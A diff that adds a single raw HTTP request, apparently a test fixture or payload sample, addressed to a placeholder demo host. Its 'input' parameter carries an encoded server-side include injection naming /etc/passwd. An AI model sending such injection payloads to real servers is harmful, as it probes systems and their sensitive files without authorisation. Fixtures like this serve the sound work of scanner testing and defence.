@@ -1,0 +1,4 @@
+GET /a?input=%26lt;!--%23fsize%20file%3D%26quot;/etc/passwd%26quot;--%26gt; HTTP/1.1
+Host: demo.example.com
+Connection: close
+
